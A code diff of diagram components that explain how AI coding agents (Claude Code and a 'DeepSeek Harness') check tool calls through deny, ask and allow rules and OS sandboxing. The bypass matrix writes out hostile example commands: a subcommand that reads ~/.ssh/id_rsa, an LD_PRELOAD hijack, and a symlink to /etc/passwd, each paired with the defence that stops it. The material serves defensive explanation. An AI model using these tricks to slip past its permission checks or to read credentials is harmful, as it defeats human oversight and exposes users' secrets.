@@ -4,78 +4,15 @@ const FONT = 'var(--font-sans)';
 const MONO = 'var(--font-mono)';
 
 /* ==========================================================================
-   9.1 Interactive Permission Decision Pipeline (920 × 390)
+   9.1 All-at-Once Permission Decision Lanes (920 × 456)
    ========================================================================== */
-export type PermissionScenarioId = 'read-file' | 'edit-workspace' | 'sensitive-path';
-
-interface PermissionScenarioSpec {
-  id: PermissionScenarioId;
-  command: string;
-  intent: string;
-  stopStage: 'allow' | 'ask' | 'deny';
-  stageNotes: {
-    hook: string;
-    deny: string;
-    ask: string;
-    allow: string;
-  };
-  outcomeTitle: string;
-  outcomeDetail: string;
-  outcomeTone: 'success' | 'warning' | 'danger';
-}
-
-const PERMISSION_SCENARIOS: Record<PermissionScenarioId, PermissionScenarioSpec> = {
-  'read-file': {
-    id: 'read-file',
-    command: 'Read("src/auth/session.ts")',
-    intent: '只读查看项目源码',
-    stopStage: 'allow',
-    stageNotes: {
-      hook: '参数合规，检查通过',
-      deny: '不是禁止项，放行',
-      ask: '只读操作无需打扰用户',
-      allow: '命中只读允许规则',
-    },
-    outcomeTitle: '自动放行，直接读取文件',
-    outcomeDetail: '低风险只读操作不弹窗，既流畅又避免用户点到麻木',
-    outcomeTone: 'success',
-  },
-  'edit-workspace': {
-    id: 'edit-workspace',
-    command: 'Bash("npm test && git status")',
-    intent: '在终端执行测试命令',
-    stopStage: 'ask',
-    stageNotes: {
-      hook: '参数合规，检查通过',
-      deny: '不是禁止项，放行',
-      ask: '执行终端命令需人工确认',
-      allow: '暂缓，等用户点头后再跑',
-    },
-    outcomeTitle: '暂停执行，弹窗请用户确认',
-    outcomeDetail: '把完整命令展示给用户，可选择“仅本次允许”或“本次会话允许”',
-    outcomeTone: 'warning',
-  },
-  'sensitive-path': {
-    id: 'sensitive-path',
-    command: 'Write(".git/hooks/pre-commit")',
-    intent: '修改 Git 钩子等高危配置',
-    stopStage: 'deny',
-    stageNotes: {
-      hook: '识别到敏感路径写入',
-      deny: '触发硬边界，直接拦截',
-      ask: '已拦截，不再往下走',
-      allow: '已拦截，绝不静默放行',
-    },
-    outcomeTitle: '立即拒绝（默认保守 Fail-Closed）',
-    outcomeDetail: '拒绝规则与敏感路径保护排在最前面，即使宽松模式也不能绕过',
-    outcomeTone: 'danger',
-  },
-};
-
-export function PermissionPipelineSvg({ scenario }: { scenario: PermissionScenarioId }) {
+export function PermissionRulesSvg() {
   const uid = useId().replace(/:/g, '');
-  const spec = PERMISSION_SCENARIOS[scenario];
 
+  const cc = 'var(--color-brand-claude)';
+  const ccSoft = 'var(--color-brand-claude-soft)';
+  const dsh = 'var(--color-brand-deepseek)';
+  const dshSoft = 'var(--color-brand-deepseek-soft)';
   const accent = 'var(--color-accent)';
   const accentSoft = 'var(--color-accent-soft)';
   const ok = 'var(--color-success)';
@@ -86,236 +23,333 @@ export function PermissionPipelineSvg({ scenario }: { scenario: PermissionScenar
   const dangerSoft = 'var(--color-danger-soft)';
   const muted = 'var(--color-text-muted)';
 
-  const arrId = `p04-perm-arr-${uid}`;
-  const arrHiId = `p04-perm-hi-${uid}`;
+  const arrOk = `p04-s1-ok-${uid}`;
+  const arrWarn = `p04-s1-w-${uid}`;
+  const arrDanger = `p04-s1-d-${uid}`;
 
-  const stages = [
+  const columns = [
+    { x: 256, w: 150, label: '第 1 关 · 仓库信任', sub: '陌生仓库配置先禁用', color: accent, soft: accentSoft },
+    { x: 418, w: 150, label: '第 2 关 · 禁止与敏感', sub: 'Deny / .git / guard()', color: danger, soft: dangerSoft },
+    { x: 580, w: 150, label: '第 3 关 · 人工确认', sub: 'Ask 弹窗 / 无头拒', color: warn, soft: warnSoft },
+    { x: 742, w: 158, label: '第 4 关 · 最终放行', sub: 'Allow 直接执行', color: ok, soft: okSoft },
+  ];
+
+  const lanes = [
     {
-      key: 'hook',
-      x: 24,
-      w: 196,
-      step: '第 1 关 · 启动前钩子',
-      title: 'PreToolUse 钩子检查',
-      sub: '可直接拦截；放行仍须过后续关',
-      note: spec.stageNotes.hook,
-      state: 'passed' as 'passed' | 'stopped' | 'skipped',
-      tone: 'accent' as 'accent' | 'danger' | 'warning' | 'success',
+      y: 78,
+      title: '① Read("src/auth/login.ts")',
+      sub: '只读查看项目代码',
+      stopCol: 3,
+      color: ok,
+      soft: okSoft,
+      arrowId: arrOk,
+      cells: [
+        { state: 'pass', text: '通过', sub: '无需项目提权' },
+        { state: 'pass', text: '通过', sub: '非禁止路径' },
+        { state: 'pass', text: '跳过', sub: '只读不打扰人' },
+        { state: 'stop', text: '自动放行', sub: '直接读取文件' },
+      ],
     },
     {
-      key: 'deny',
-      x: 248,
-      w: 196,
-      step: '第 2 关 · 最高优先级',
-      title: '一票否决与敏感红线',
-      sub: 'Deny 规则 / .git / ~/.ssh',
-      note: spec.stageNotes.deny,
-      state: spec.stopStage === 'deny' ? ('stopped' as const) : ('passed' as const),
-      tone: 'danger' as const,
+      y: 158,
+      title: '② Bash("npm test")',
+      sub: '在终端运行测试命令',
+      stopCol: 2,
+      color: warn,
+      soft: warnSoft,
+      arrowId: arrWarn,
+      cells: [
+        { state: 'pass', text: '通过', sub: '参数格式合法' },
+        { state: 'pass', text: '通过', sub: '未命中禁止项' },
+        { state: 'stop', text: '停下问人', sub: '无头模式则拒绝' },
+        { state: 'skip', text: '待确认后执行', sub: '不会静默放行' },
+      ],
     },
     {
-      key: 'ask',
-      x: 472,
-      w: 196,
-      step: '第 3 关 · 停下来问人',
-      title: '人工确认规则',
-      sub: 'Ask 规则 / 越界动作弹窗',
-      note: spec.stageNotes.ask,
-      state:
-        spec.stopStage === 'deny'
-          ? ('skipped' as const)
-          : spec.stopStage === 'ask'
-            ? ('stopped' as const)
-            : ('passed' as const),
-      tone: 'warning' as const,
-    },
-    {
-      key: 'allow',
-      x: 696,
-      w: 200,
-      step: '第 4 关 · 最终出口',
-      title: 'Allow 放行或兜底',
-      sub: '未命中则询问（无头模式拒）',
-      note: spec.stageNotes.allow,
-      state: spec.stopStage === 'allow' ? ('stopped' as const) : ('skipped' as const),
-      tone: 'success' as const,
+      y: 238,
+      title: '③ Write(".git/hooks/...")',
+      sub: '改写 Git 钩子等敏感文件',
+      stopCol: 1,
+      color: danger,
+      soft: dangerSoft,
+      arrowId: arrDanger,
+      cells: [
+        { state: 'pass', text: '进入检查', sub: '识别敏感路径' },
+        { state: 'stop', text: '当场拦下', sub: '宽松模式绕不过' },
+        { state: 'skip', text: '不再往下走', sub: '已触发硬底线' },
+        { state: 'skip', text: '绝不自动放行', sub: '禁止大于允许' },
+      ],
     },
   ];
 
-  const toneColor = (t: 'accent' | 'danger' | 'warning' | 'success') =>
-    t === 'danger' ? danger : t === 'warning' ? warn : t === 'success' ? ok : accent;
-  const toneSoft = (t: 'accent' | 'danger' | 'warning' | 'success') =>
-    t === 'danger' ? dangerSoft : t === 'warning' ? warnSoft : t === 'success' ? okSoft : accentSoft;
-
-  const outcomeColor =
-    spec.outcomeTone === 'danger' ? danger : spec.outcomeTone === 'warning' ? warn : ok;
-  const outcomeSoft =
-    spec.outcomeTone === 'danger' ? dangerSoft : spec.outcomeTone === 'warning' ? warnSoft : okSoft;
-
   return (
     <svg
-      viewBox="0 0 920 390"
+      viewBox="0 0 920 456"
       className="h-auto w-full select-none"
       role="img"
-      aria-label="权限裁决流水线图解：展示一次工具调用依次经过前置校验、一票否决红线、人工确认规则和最终放行出口的完整流程"
+      aria-label="权限判断三路并排图：同时展示只读代码、运行测试、改写敏感路径三种调用依次穿过四道权限关卡后的不同停留位置"
     >
       <defs>
-        <marker
-          id={arrId}
-          viewBox="0 0 10 10"
-          refX="8"
-          refY="5"
-          markerWidth="5.5"
-          markerHeight="5.5"
-          orient="auto-start-reverse"
-        >
-          <path d="M 1 1 L 9 5 L 1 9 z" fill={muted} />
+        <marker id={arrOk} viewBox="0 0 10 10" refX="8" refY="5" markerWidth="5" markerHeight="5" orient="auto-start-reverse">
+          <path d="M 1 1 L 9 5 L 1 9 z" fill={ok} />
         </marker>
-        <marker
-          id={arrHiId}
-          viewBox="0 0 10 10"
-          refX="8"
-          refY="5"
-          markerWidth="5.5"
-          markerHeight="5.5"
-          orient="auto-start-reverse"
-        >
-          <path d="M 1 1 L 9 5 L 1 9 z" fill={outcomeColor} />
+        <marker id={arrWarn} viewBox="0 0 10 10" refX="8" refY="5" markerWidth="5" markerHeight="5" orient="auto-start-reverse">
+          <path d="M 1 1 L 9 5 L 1 9 z" fill={warn} />
+        </marker>
+        <marker id={arrDanger} viewBox="0 0 10 10" refX="8" refY="5" markerWidth="5" markerHeight="5" orient="auto-start-reverse">
+          <path d="M 1 1 L 9 5 L 1 9 z" fill={danger} />
         </marker>
       </defs>
 
-      {/* Top Incoming Tool Call Banner */}
-      <rect x="24" y="14" width="872" height="58" rx="14" fill="var(--color-bg-nested)" />
-      <rect x="38" y="29" width="96" height="26" rx="13" fill={accentSoft} />
-      <text x="86" y="46" textAnchor="middle" fill={accent} fontSize="10.2" fontWeight="800" fontFamily={FONT}>
-        模型请求调用
+      {/* Column Headers */}
+      <rect x="20" y="14" width="224" height="50" rx="12" fill="var(--color-bg-nested)" />
+      <text x="132" y="36" textAnchor="middle" fill="var(--color-text-primary)" fontSize="10.8" fontWeight="800" fontFamily={FONT}>
+        三类典型工具调用
       </text>
-      <text x="148" y="46" fill="var(--color-text-primary)" fontSize="12.2" fontWeight="700" fontFamily={MONO}>
-        {spec.command}
-      </text>
-      <text x="880" y="46" textAnchor="end" fill="var(--color-text-secondary)" fontSize="10.5" fontWeight="600" fontFamily={FONT}>
-        场景：{spec.intent}
+      <text x="132" y="53" textAnchor="middle" fill="var(--color-text-muted)" fontSize="9.2" fontFamily={FONT}>
+        同一套规则，一眼看清各自停在哪一关
       </text>
 
-      {/* Main Deterministic Precedence Pipeline */}
-      {stages.map((s, i) => {
-        const isStopped = s.state === 'stopped';
-        const isSkipped = s.state === 'skipped';
-        const c = toneColor(s.tone);
-        const soft = toneSoft(s.tone);
-        const cardFill = isStopped ? soft : 'var(--color-bg-nested)';
-        const activeArrow =
-          i === 0 ||
-          (i === 1 && spec.stopStage !== 'deny') ||
-          (i === 2 && spec.stopStage === 'allow');
+      {columns.map((col) => (
+        <g key={col.label}>
+          <rect x={col.x} y="14" width={col.w} height="50" rx="12" fill={col.soft} />
+          <text x={col.x + col.w / 2} y="35" textAnchor="middle" fill={col.color} fontSize="10.2" fontWeight="800" fontFamily={FONT}>
+            {col.label}
+          </text>
+          <text x={col.x + col.w / 2} y="53" textAnchor="middle" fill="var(--color-text-secondary)" fontSize="9" fontFamily={FONT}>
+            {col.sub}
+          </text>
+        </g>
+      ))}
 
-        return (
-          <g key={s.key} opacity={isSkipped ? 0.45 : 1}>
-            <rect
-              x={s.x}
-              y="98"
-              width={s.w}
-              height="146"
-              rx="14"
-              fill={cardFill}
-              stroke={isStopped ? c : 'none'}
-              strokeWidth="1.5"
-            />
-            <rect x={s.x + 12} y="112" width={s.w - 24} height="22" rx="11" fill={isStopped ? 'var(--color-bg-nested)' : soft} />
-            <text
-              x={s.x + s.w / 2}
-              y="126.5"
-              textAnchor="middle"
-              fill={c}
-              fontSize="9.4"
-              fontWeight="800"
-              fontFamily={FONT}
-            >
-              {s.step}
-            </text>
+      {/* 3 Parallel Lanes */}
+      {lanes.map((lane) => (
+        <g key={lane.title}>
+          {/* Left Call Card */}
+          <rect x="20" y={lane.y} width="224" height="66" rx="13" fill="var(--color-bg-nested)" />
+          <rect x="28" y={lane.y + 12} width="5" height="42" rx="2.5" fill={lane.color} />
+          <text x="42" y={lane.y + 28} fill="var(--color-text-primary)" fontSize="10.6" fontWeight="800" fontFamily={MONO}>
+            {lane.title}
+          </text>
+          <text x="42" y={lane.y + 49} fill="var(--color-text-secondary)" fontSize="9.6" fontFamily={FONT}>
+            {lane.sub}
+          </text>
 
-            <text
-              x={s.x + 14}
-              y="157"
-              fill="var(--color-text-primary)"
-              fontSize="11.4"
-              fontWeight="800"
-              fontFamily={FONT}
-            >
-              {s.title}
-            </text>
-            <text
-              x={s.x + 14}
-              y="176"
-              fill="var(--color-text-muted)"
-              fontSize="9.4"
-              fontFamily={FONT}
-            >
-              {s.sub}
-            </text>
+          {/* Connector from Call Card to Col 0 */}
+          <line x1="244" y1={lane.y + 33} x2="253" y2={lane.y + 33} stroke={lane.color} strokeWidth="1.8" />
 
-            <line
-              x1={s.x + 14}
-              y1="192"
-              x2={s.x + s.w - 14}
-              y2="192"
-              stroke="var(--color-border-subtle)"
-              strokeWidth="1"
-            />
+          {/* 4 Gate Cells */}
+          {columns.map((col, idx) => {
+            const cell = lane.cells[idx];
+            const isStop = cell.state === 'stop';
+            const isSkip = cell.state === 'skip';
+            return (
+              <g key={col.label} opacity={isSkip ? 0.42 : 1}>
+                <rect
+                  x={col.x}
+                  y={lane.y}
+                  width={col.w}
+                  height="66"
+                  rx="13"
+                  fill={isStop ? lane.soft : 'var(--color-bg-nested)'}
+                  stroke={isStop ? lane.color : 'none'}
+                  strokeWidth="1.5"
+                />
+                <text
+                  x={col.x + col.w / 2}
+                  y={lane.y + 28}
+                  textAnchor="middle"
+                  fill={isStop ? lane.color : isSkip ? muted : 'var(--color-text-primary)'}
+                  fontSize={isStop ? '11.2' : '10.2'}
+                  fontWeight="800"
+                  fontFamily={FONT}
+                >
+                  {isStop ? `● ${cell.text}` : cell.state === 'pass' ? `✓ ${cell.text}` : cell.text}
+                </text>
+                <text
+                  x={col.x + col.w / 2}
+                  y={lane.y + 49}
+                  textAnchor="middle"
+                  fill={isStop ? 'var(--color-text-primary)' : 'var(--color-text-muted)'}
+                  fontSize="9.2"
+                  fontFamily={FONT}
+                >
+                  {cell.sub}
+                </text>
 
-            <text
-              x={s.x + 14}
-              y="214"
-              fill={isStopped ? c : 'var(--color-text-secondary)'}
-              fontSize="9.8"
-              fontWeight={isStopped ? '700' : '500'}
-              fontFamily={FONT}
-            >
-              {s.note}
-            </text>
+                {/* Arrow to next gate if we continue past this column */}
+                {idx < columns.length - 1 && idx < lane.stopCol && (
+                  <line
+                    x1={col.x + col.w + 1}
+                    y1={lane.y + 33}
+                    x2={columns[idx + 1].x - 4}
+                    y2={lane.y + 33}
+                    stroke={lane.color}
+                    strokeWidth="1.8"
+                    markerEnd={`url(#${lane.arrowId})`}
+                  />
+                )}
+              </g>
+            );
+          })}
+        </g>
+      ))}
 
-            {i < stages.length - 1 && (
-              <line
-                x1={s.x + s.w + 2}
-                y1="171"
-                x2={stages[i + 1].x - 6}
-                y2="171"
-                stroke={activeArrow ? outcomeColor : muted}
-                strokeWidth={activeArrow ? '2' : '1.4'}
-                strokeDasharray={activeArrow ? undefined : '4 3'}
-                markerEnd={`url(#${activeArrow ? arrHiId : arrId})`}
-              />
-            )}
-          </g>
-        );
-      })}
-
-      {/* Final Decision Banner */}
-      <rect x="24" y="268" width="872" height="58" rx="14" fill={outcomeSoft} />
-      <rect x="38" y="284" width="12" height="26" rx="6" fill={outcomeColor} />
-      <text x="64" y="294" fill={outcomeColor} fontSize="11.6" fontWeight="800" fontFamily={FONT}>
-        结果：{spec.outcomeTitle}
+      {/* Bottom Dual-Engine Comparison */}
+      <rect x="20" y="322" width="434" height="118" rx="14" fill={ccSoft} />
+      <rect x="34" y="334" width="96" height="22" rx="11" fill="var(--color-bg-nested)" />
+      <text x="82" y="349" textAnchor="middle" fill={cc} fontSize="9.6" fontWeight="800" fontFamily={FONT}>
+        Claude Code
       </text>
-      <text x="64" y="314" fill="var(--color-text-primary)" fontSize="10.4" fontFamily={FONT}>
-        {spec.outcomeDetail}
+      <text x="140" y="349" fill="var(--color-text-primary)" fontSize="10.4" fontWeight="800" fontFamily={FONT}>
+        5 种模式 + 规则表（Deny ＞ Ask ＞ Allow）
+      </text>
+      <text x="34" y="376" fill="var(--color-text-secondary)" fontSize="9.6" fontFamily={FONT}>
+        • 首次进陌生目录先弹信任确认，不信任就禁用项目自带的 Hook 和配置
+      </text>
+      <text x="34" y="397" fill="var(--color-text-secondary)" fontSize="9.6" fontFamily={FONT}>
+        • 显式 Deny 与 .git / .claude / .bashrc 保护排在 bypassPermissions 之前
+      </text>
+      <text x="34" y="418" fill="var(--color-text-secondary)" fontSize="9.6" fontFamily={FONT}>
+        • CI 无头环境切 dontAsk 模式，所有需要问人的操作自动转为拒绝
       </text>
 
-      {/* Bottom Rule Priority Footnote */}
-      <rect x="24" y="340" width="872" height="36" rx="10" fill="var(--color-bg-nested)" />
-      <text x="460" y="362" textAnchor="middle" fill="var(--color-text-secondary)" fontSize="10.2" fontWeight="600" fontFamily={FONT}>
-        配置覆盖顺序：组织托管 ＞ 命令行参数 ＞ 项目本地 ＞ 仓库共享 ＞ 全局个人；各层规则合并后始终按 Deny ＞ Ask ＞ Allow 裁决
+      <rect x="466" y="322" width="434" height="118" rx="14" fill={dshSoft} />
+      <rect x="480" y="334" width="124" height="22" rx="11" fill="var(--color-bg-nested)" />
+      <text x="542" y="349" textAnchor="middle" fill={dsh} fontSize="9.6" fontWeight="800" fontFamily={FONT}>
+        DeepSeek Harness
+      </text>
+      <text x="614" y="349" fill="var(--color-text-primary)" fontSize="10.4" fontWeight="800" fontFamily={FONT}>
+        两项配置组合 + 审批后 guard() 守卫
+      </text>
+      <text x="480" y="376" fill="var(--color-text-secondary)" fontSize="9.6" fontFamily={FONT}>
+        • 不从目标代码仓库自动读放行配置，权限完全由宿主程序统一控制
+      </text>
+      <text x="480" y="397" fill="var(--color-text-secondary)" fontSize="9.6" fontFamily={FONT}>
+        • 拆成「沙箱范围 × 审批方式」两项设置，未显式配置时默认最保守只读
+      </text>
+      <text x="480" y="418" fill="var(--color-text-secondary)" fontSize="9.6" fontFamily={FONT}>
+        • 审批后仍有 guard()：只能拒绝不能放行，可用来锁死 .git/ 等敏感红线
       </text>
     </svg>
   );
 }
 
 /* ==========================================================================
-   9.2 OS Sandbox Boundary Cross-Section (920 × 396)
+   9.2 All-at-Once Pre-Execution Bypass Comparison Matrix (920 × 456)
    ========================================================================== */
-export type SandboxViewMode = 'unsandboxed' | 'sandboxed';
+export function PreExecCheckSvg() {
+  const cc = 'var(--color-brand-claude)';
+  const ccSoft = 'var(--color-brand-claude-soft)';
+  const dsh = 'var(--color-brand-deepseek)';
+  const dshSoft = 'var(--color-brand-deepseek-soft)';
+  const danger = 'var(--color-danger)';
+  const dangerSoft = 'var(--color-danger-soft)';
+  const ok = 'var(--color-success)';
+  const okSoft = 'var(--color-success-soft)';
 
-export function SandboxIsolationSvg({ mode }: { mode: SandboxViewMode }) {
+  const rows = [
+    {
+      y: 58,
+      tag: '① 命令夹带子命令',
+      code: 'echo $(cat ~/.ssh/id_rsa)',
+      why: '只看开头是不是 echo、或按空格切词，括号里的敏感子命令会直接漏放。',
+      cc: '用 tree-sitter 真正解析 Bash 语法：遇 $()、变量展开、循环等复杂结构一律判为太复杂、强制问人，外加 23 项静态检查。',
+      dsh: '不指望靠字符串白名单堵住所有 Shell 写法：终端命令直接关进下一节的操作系统沙箱，越界写入由内核拦住。',
+    },
+    {
+      y: 174,
+      tag: '② 环境变量劫持',
+      code: 'LD_PRELOAD=/evil.so npm test',
+      why: '如果为匹配 npm test 把命令开头的环境变量全都去掉，危险变量也会被一起放行。',
+      cc: '只允许跳过安全白名单里的变量（如 NODE_ENV、LANG、TZ）；LD_PRELOAD、PATH、NODE_OPTIONS 等绝不跳过，直接拦截。',
+      dsh: '子进程按最小需要传环境变量；拉起外部 MCP 子进程前自动清空宿主环境里的密钥，并配合 OS 沙箱兜底。',
+    },
+    {
+      y: 290,
+      tag: '③ 软链接、大小写与误覆盖',
+      code: 'ln -s /etc/passwd ./src/a.txt',
+      why: '只看路径文字看似在项目内，实际指向系统文件；混写 .cLauDe 还能绕过大小写黑名单。',
+      cc: '先解析软链接真实目标再比对目录；.git、.claude、.bashrc 等敏感路径全平台统一转小写比对，杜绝混写绕过。',
+      dsh: '写文件前实时解析真实路径防中途偷换软链接；并强制“修改或删除前必须先读过”，写入时核对版本防覆盖外部改动。',
+    },
+  ];
+
+  return (
+    <svg
+      viewBox="0 0 920 456"
+      className="h-auto w-full select-none"
+      role="img"
+      aria-label="三类常见绕过与双引擎防御对照图：同屏展示命令夹带、环境变量劫持、软链接与大小写绕过为什么会躲过简单黑名单，以及 Claude Code 和 DeepSeek Harness 如何拦截"
+    >
+      {/* Column Headers */}
+      <rect x="20" y="14" width="292" height="34" rx="10" fill={dangerSoft} />
+      <text x="166" y="35" textAnchor="middle" fill={danger} fontSize="10.4" fontWeight="800" fontFamily={FONT}>
+        常见绕过例子 &amp; 简单规则为何失守
+      </text>
+
+      <rect x="324" y="14" width="282" height="34" rx="10" fill={ccSoft} />
+      <text x="465" y="35" textAnchor="middle" fill={cc} fontSize="10.4" fontWeight="800" fontFamily={FONT}>
+        Claude Code 怎么拦
+      </text>
+
+      <rect x="618" y="14" width="282" height="34" rx="10" fill={dshSoft} />
+      <text x="759" y="35" textAnchor="middle" fill={dsh} fontSize="10.4" fontWeight="800" fontFamily={FONT}>
+        DeepSeek Harness 怎么拦
+      </text>
+
+      {/* 3 Rows Side by Side */}
+      {rows.map((row) => (
+        <g key={row.tag}>
+          {/* Left: Bypass Example */}
+          <rect x="20" y={row.y} width="292" height="104" rx="13" fill="var(--color-bg-nested)" />
+          <text x="34" y={row.y + 21} fill={danger} fontSize="10" fontWeight="800" fontFamily={FONT}>
+            {row.tag}
+          </text>
+          <rect x="32" y={row.y + 29} width="268" height="24" rx="7" fill={dangerSoft} />
+          <text x="42" y={row.y + 45} fill="var(--color-text-primary)" fontSize="9.8" fontWeight="700" fontFamily={MONO}>
+            {row.code}
+          </text>
+          <foreignObject x="34" y={row.y + 57} width="264" height="44">
+            <div style={{ fontFamily: FONT, fontSize: '10.3px', lineHeight: 1.48, color: 'var(--color-text-secondary)' }}>
+              {row.why}
+            </div>
+          </foreignObject>
+
+          {/* Middle: Claude Code */}
+          <rect x="324" y={row.y} width="282" height="104" rx="13" fill={ccSoft} />
+          <rect x="334" y={row.y + 10} width="262" height="84" rx="10" fill="var(--color-bg-nested)" />
+          <foreignObject x="344" y={row.y + 17} width="242" height="72">
+            <div style={{ fontFamily: FONT, fontSize: '10.5px', lineHeight: 1.52, color: 'var(--color-text-secondary)' }}>
+              {row.cc}
+            </div>
+          </foreignObject>
+
+          {/* Right: DeepSeek Harness */}
+          <rect x="618" y={row.y} width="282" height="104" rx="13" fill={dshSoft} />
+          <rect x="628" y={row.y + 10} width="262" height="84" rx="10" fill="var(--color-bg-nested)" />
+          <foreignObject x="638" y={row.y + 17} width="242" height="72">
+            <div style={{ fontFamily: FONT, fontSize: '10.5px', lineHeight: 1.52, color: 'var(--color-text-secondary)' }}>
+              {row.dsh}
+            </div>
+          </foreignObject>
+        </g>
+      ))}
+
+      {/* Bottom Summary */}
+      <rect x="20" y="408" width="880" height="36" rx="11" fill={okSoft} />
+      <text x="460" y="430" textAnchor="middle" fill={ok} fontSize="10.4" fontWeight="800" fontFamily={FONT}>
+        共同底线：看不懂的复杂命令宁可问人也绝不靠正则硬猜；写文件必须查解析后的真实路径，且最好先读后改
+      </text>
+    </svg>
+  );
+}
+
+/* ==========================================================================
+   9.3 OS Sandbox Isolation & Temporary Escalation (920 × 448)
+   ========================================================================== */
+export function OsSandboxSvg() {
   const uid = useId().replace(/:/g, '');
-  const isSandboxed = mode === 'sandboxed';
 
   const ok = 'var(--color-success)';
   const okSoft = 'var(--color-success-soft)';
@@ -328,444 +362,539 @@ export function SandboxIsolationSvg({ mode }: { mode: SandboxViewMode }) {
   const dsh = 'var(--color-brand-deepseek)';
   const dshSoft = 'var(--color-brand-deepseek-soft)';
 
-  const arrBad = `p04-sb-bad-${uid}`;
+  const arrStep = `p04-s3-step-${uid}`;
 
   return (
     <svg
-      viewBox="0 0 920 396"
+      viewBox="0 0 920 448"
       className="h-auto w-full select-none"
       role="img"
-      aria-label="操作系统级沙箱隔离剖面图：对比无沙箱与开启 OS 沙箱后，命令及其子进程在工作区、敏感目录与外网上的不同访问边界"
+      aria-label="操作系统沙箱隔离剖面图：展示已放行的脚本与子进程如何被操作系统隔离墙限制在当前项目目录内，拦截对系统文件、个人密钥和外网的越界访问，以及单次申请放宽权限的流程"
     >
       <defs>
-        <marker id={arrBad} viewBox="0 0 10 10" refX="8" refY="5" markerWidth="5.5" markerHeight="5.5" orient="auto-start-reverse">
-          <path d="M 1 1 L 9 5 L 1 9 z" fill={danger} />
+        <marker id={arrStep} viewBox="0 0 10 10" refX="8" refY="5" markerWidth="5.5" markerHeight="5.5" orient="auto-start-reverse">
+          <path d="M 1 1 L 9 5 L 1 9 z" fill={dsh} />
         </marker>
       </defs>
 
-      {/* Top Mode Banner */}
-      <rect x="20" y="12" width="880" height="38" rx="11" fill={isSandboxed ? okSoft : dangerSoft} />
-      <text
-        x="460"
-        y="35"
-        textAnchor="middle"
-        fill={isSandboxed ? ok : danger}
-        fontSize="11.2"
-        fontWeight="800"
-        fontFamily={FONT}
-      >
-        {isSandboxed
-          ? '开启 OS 沙箱后：哪怕放行了脚本，操作系统内核也会把它死死关在当前项目里，越界写入与外连直接被拦'
-          : '无沙箱时（仅靠文字白名单）：只要放行了 python 或 npm，脚本内部照样可以越界改系统文件或把密钥发往外网'}
+      {/* Top Banner */}
+      <rect x="20" y="12" width="880" height="38" rx="11" fill={okSoft} />
+      <text x="460" y="35" textAnchor="middle" fill={ok} fontSize="11.2" fontWeight="800" fontFamily={FONT}>
+        分工清晰：权限规则管“能不能启动命令”，操作系统沙箱管“就算放行了 python / npm，它和子进程最多能碰到哪里”
       </text>
 
-      {/* Left Zone: Allowed Workspace Container */}
-      <rect
-        x="20"
-        y="66"
-        width="370"
-        height="262"
-        rx="18"
-        fill="var(--color-bg-nested)"
-        stroke={isSandboxed ? ok : warn}
-        strokeWidth={isSandboxed ? '1.8' : '1.2'}
-        strokeDasharray={isSandboxed ? undefined : '6 4'}
-      />
-      <rect x="36" y="80" width="142" height="24" rx="12" fill={isSandboxed ? okSoft : warnSoft} />
-      <text
-        x="107"
-        y="95.5"
-        textAnchor="middle"
-        fill={isSandboxed ? ok : warn}
-        fontSize="10.2"
-        fontWeight="800"
-        fontFamily={FONT}
-      >
-        {isSandboxed ? '隔离房间（项目区）' : '无边界宿主机运行'}
+      {/* Left: Workspace Box */}
+      <rect x="20" y="64" width="328" height="266" rx="16" fill="var(--color-bg-nested)" stroke={ok} strokeWidth="1.6" />
+      <rect x="34" y="78" width="136" height="24" rx="12" fill={okSoft} />
+      <text x="102" y="94" textAnchor="middle" fill={ok} fontSize="10" fontWeight="800" fontFamily={FONT}>
+        隔离范围（项目内）
       </text>
-      <text x="188" y="96" fill="var(--color-text-secondary)" fontSize="10.2" fontWeight="600" fontFamily={FONT}>
+      <text x="180" y="94" fill="var(--color-text-secondary)" fontSize="9.8" fontWeight="600" fontFamily={FONT}>
         当前工作目录
       </text>
 
-      {/* Agent Process Box */}
-      <rect x="36" y="118" width="338" height="62" rx="12" fill="var(--color-bg-surface)" />
-      <text x="52" y="141" fill="var(--color-text-primary)" fontSize="11.2" fontWeight="800" fontFamily={FONT}>
-        看似无害的命令及其启动的子进程
+      <rect x="34" y="114" width="300" height="58" rx="12" fill="var(--color-bg-surface)" />
+      <text x="48" y="136" fill="var(--color-text-primary)" fontSize="10.8" fontWeight="800" fontFamily={FONT}>
+        已放行的命令及其派生的子进程
       </text>
-      <text x="52" y="162" fill="var(--color-text-secondary)" fontSize="9.8" fontFamily={MONO}>
+      <text x="48" y="156" fill="var(--color-text-secondary)" fontSize="9.6" fontFamily={MONO}>
         python run_test.py  /  npm test
       </text>
 
-      {/* Inside Workspace Writable Targets */}
-      <rect x="36" y="196" width="162" height="54" rx="11" fill={okSoft} />
-      <text x="50" y="218" fill={ok} fontSize="10.4" fontWeight="800" fontFamily={FONT}>
+      <rect x="34" y="184" width="144" height="54" rx="11" fill={okSoft} />
+      <text x="46" y="205" fill={ok} fontSize="10.2" fontWeight="800" fontFamily={FONT}>
         项目源码（可读写）
       </text>
-      <text x="50" y="236" fill="var(--color-text-secondary)" fontSize="9.4" fontFamily={MONO}>
+      <text x="46" y="224" fill="var(--color-text-secondary)" fontSize="9.2" fontFamily={MONO}>
         ./src/**  ./tests/**
       </text>
 
-      <rect x="212" y="196" width="162" height="54" rx="11" fill={okSoft} />
-      <text x="226" y="218" fill={ok} fontSize="10.4" fontWeight="800" fontFamily={FONT}>
+      <rect x="190" y="184" width="144" height="54" rx="11" fill={okSoft} />
+      <text x="202" y="205" fill={ok} fontSize="10.2" fontWeight="800" fontFamily={FONT}>
         临时目录（可读写）
       </text>
-      <text x="226" y="236" fill="var(--color-text-secondary)" fontSize="9.4" fontFamily={MONO}>
-        /tmp/sandbox-*
+      <text x="202" y="224" fill="var(--color-text-secondary)" fontSize="9.2" fontFamily={FONT}>
+        会话专用临时目录
       </text>
 
-      {/* Protected path inside workspace */}
-      <rect x="36" y="264" width="338" height="48" rx="11" fill={isSandboxed ? dshSoft : dangerSoft} />
-      <text
-        x="50"
-        y="285"
-        fill={isSandboxed ? dsh : danger}
-        fontSize="10.2"
-        fontWeight="800"
-        fontFamily={FONT}
-      >
-        项目内的敏感目录：.git/ 与配置文件
+      <rect x="34" y="250" width="300" height="66" rx="11" fill={dshSoft} />
+      <text x="48" y="272" fill={dsh} fontSize="10.2" fontWeight="800" fontFamily={FONT}>
+        锁住自身配置：禁写 settings.json
       </text>
-      <text x="50" y="302" fill="var(--color-text-secondary)" fontSize="9.4" fontFamily={FONT}>
-        {isSandboxed
-          ? '默认保护为只读或需确认，防止脚本改写 Git 钩子埋后门'
